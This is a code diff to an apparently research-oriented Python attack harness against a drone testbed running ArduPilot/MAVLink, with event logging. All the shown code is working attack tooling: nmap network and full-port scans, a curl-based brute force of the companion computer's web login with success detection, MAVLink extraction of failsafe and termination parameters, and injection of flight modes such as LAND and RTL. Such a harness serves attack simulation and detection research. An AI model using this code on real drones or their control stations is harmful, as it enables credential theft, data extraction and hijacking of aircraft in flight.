@@ -17,8 +17,11 @@ import subprocess
 import sys
 import time
 
-ROUTER = "tcp:10.13.0.3:5760"
+import os
+
+ROUTER = os.environ.get("ATT_ROUTER", "tcp:10.13.0.3:5760")     # the attacker's CURRENT belief of the endpoint
 CC_WEB = "http://10.13.0.3:3000/login"
+COPTER_MODES = {"LAND": 9, "RTL": 6, "LOITER": 5, "GUIDED": 4, "AUTO": 3}
 
 
 def emit(attack, event, **kw):
@@ -26,22 +29,54 @@ def emit(attack, event, **kw):
 
 
 def mav(attack):
+    """Connect and lock onto the autopilot's heartbeat (sysid 1, a real autopilot type).
+    The router also forwards GCS/MAVProxy heartbeats, so the first heartbeat is not necessarily the FC."""
     from pymavlink import mavutil
-    m = mavutil.mavlink_connection(ROUTER, source_system=255, source_component=190)
-    hb = m.wait_heartbeat(timeout=15)
-    emit(attack, "connected", ok=hb is not None, target=m.target_system)
+    try:
+        m = mavutil.mavlink_connection(ROUTER, source_system=255, source_component=190, retries=2)
+    except Exception as e:
+        emit(attack, "connected", ok=False, error=repr(e)[:120])
+        raise
+    hb, t_end = None, time.time() + 15
+    while time.time() < t_end:
+        x = m.recv_match(type="HEARTBEAT", blocking=True, timeout=1)
+        if x is not None and x.get_srcSystem() == 1 and x.autopilot != mavutil.mavlink.MAV_AUTOPILOT_INVALID:
+            hb = x
+            break
+    if hb is not None:
+        m.target_system, m.target_component = 1, hb.get_srcComponent()
+    emit(attack, "connected", ok=hb is not None, target=m.target_system,
+         armed=bool(hb.base_mode & 128) if hb else None, custom_mode=hb.custom_mode if hb else None,
+         mav_type=hb.type if hb else None)
+    if hb is None:
+        raise RuntimeError("no autopilot heartbeat")
     return m, mavutil
 
 
 # ----------------------------------------------------------------------------- reconnaissance
 def recon_scan(a, dur, rate):
     """Drone/CC/GCS discovery (wiki: Drone Discovery, Companion Computer Discovery): host + port scan."""
+    """ATT_SCAN=full additionally sweeps all TCP ports of the CC (an attacker whose endpoint went stale)."""
     emit(a, "start")
-    for cmd in (["nmap", "-n", "-sS", "-T4", "--top-ports", "251", "10.13.0.0/24"],
-                ["nmap", "-n", "-sS", "-sV", "-T4", "-p", "22,554,3000,5760,5762,5763,8000", "10.13.0.2-5"]):
-        r = subprocess.run(cmd, capture_output=True, text=True, timeout=max(30, dur))
-        emit(a, "nmap_done", cmd=" ".join(cmd[:4]), open_lines=sum("open" in l for l in r.stdout.splitlines()))
-    emit(a, "end")
+    cmds = [["nmap", "-n", "-sS", "-T4", "--top-ports", "251", "-oG", "-", "10.13.0.0/24"],
+            ["nmap", "-n", "-sS", "-sV", "--version-light", "-T4", "-p", "22,554,3000,5760,5762,5763,8000",
+             "-oG", "-", "10.13.0.2-5"]]
+    if os.environ.get("ATT_SCAN") == "full":
+        cmds.append(["nmap", "-n", "-sS", "-T5", "--min-rate", "5000", "-p", "1-65535", "-oG", "-", "10.13.0.3"])
+    open_ports = {}
+    for cmd in cmds:
+        try:
+            r = subprocess.run(cmd, capture_output=True, text=True, timeout=max(60, 2 * dur))
+            out = r.stdout
+        except subprocess.TimeoutExpired as e:
+            out = (e.stdout or b"").decode() if isinstance(e.stdout, bytes) else (e.stdout or "")
+            emit(a, "nmap_timeout", cmd=" ".join(cmd[:5]))
+        for line in out.splitlines():
+            if "Ports:" in line:
+                host = line.split()[1]
+                ports = [int(p.split("/")[0]) for p in line.split("Ports:")[1].split(",") if "/open/" in p]
+                open_ports.setdefault(host, set()).update(ports)
+    emit(a, "end", open_ports={h: sorted(p) for h, p in open_ports.items()})
 
 
 def mavlink_fingerprint(a, dur, rate):
@@ -59,19 +94,27 @@ def mavlink_fingerprint(a, dur, rate):
 # ----------------------------------------------------------------------------- credential access
 def cc_bruteforce(a, dur, rate):
     """Companion Computer Web UI login brute force (wiki), password list from rockyou-style top list."""
+    """ATT_WORDLIST=dvd adds drone-themed guesses (incl. the DVD default); generic lists do not contain it,
+    so success / failure is a real outcome of the attacker's resources, not a script flag."""
     words = ["123456", "password", "admin", "12345678", "qwerty", "drone", "letmein", "dvd", "root",
              "toor", "changeme", "admin123", "pass", "1234", "uav", "companion", "pi", "raspberry"]
+    if os.environ.get("ATT_WORDLIST") == "dvd":
+        words = words[:9] + ["ardupilot", "mavlink", "cyberdrone", "skydrone"] + words[9:]
     emit(a, "start")
-    t_end, n = time.time() + dur, 0
-    while time.time() < t_end:
+    t_end, n, found = time.time() + dur, 0, None
+    while time.time() < t_end and found is None:
         for w in words:
-            subprocess.run(["curl", "-s", "-m", "3", "-o", "/dev/null", "-c", "/tmp/cj", "-b", "/tmp/cj",
-                            "-d", f"username=admin&password={w}", CC_WEB], capture_output=True)
+            r = subprocess.run(["curl", "-s", "-m", "3", "-o", "/dev/null", "-w", "%{http_code} %{redirect_url}",
+                                "-d", f"username=admin&password={w}", CC_WEB], capture_output=True, text=True)
             n += 1
+            code, _, loc = r.stdout.partition(" ")
+            if code in ("301", "302", "303") and "login" not in loc:
+                found = w
+                break
             time.sleep(1.0 / rate)
             if time.time() >= t_end:
                 break
-    emit(a, "end", attempts=n)
+    emit(a, "end", attempts=n, success=found is not None)
 
 
 # ----------------------------------------------------------------------------- exfiltration
@@ -79,11 +122,14 @@ def param_extract(a, dur, rate):
     m, mu = mav(a)
     emit(a, "start")
     m.mav.param_request_list_send(m.target_system, m.target_component)
-    t_end, n = time.time() + dur, 0
+    t_end, n, names = time.time() + dur, 0, set()
     while time.time() < t_end:
-        if m.recv_match(type="PARAM_VALUE", blocking=True, timeout=1):
+        x = m.recv_match(type="PARAM_VALUE", blocking=True, timeout=1)
+        if x:
             n += 1
-    emit(a, "end", params=n)
+            names.add(x.param_id)
+    emit(a, "end", params=n, has_batt=any(k.startswith("BATT") for k in names),
+         has_fs=any(k.startswith("FS_") for k in names), has_term=any("TERM" in k for k in names))
 
 
 def mission_extract(a, dur, rate):
@@ -133,7 +179,7 @@ def mode_inject(a, dur, rate):
     t_end, i = time.time() + dur, 0
     while time.time() < t_end:
         mode = modes[i % len(modes)]
-        m.set_mode(m.mode_mapping()[mode])
+        m.mav.set_mode_send(m.target_system, mu.mavlink.MAV_MODE_FLAG_CUSTOM_MODE_ENABLED, COPTER_MODES[mode])
         emit(a, "set_mode", mode=mode)
         i += 1
         time.sleep(max(2.0, 1.0 / rate))
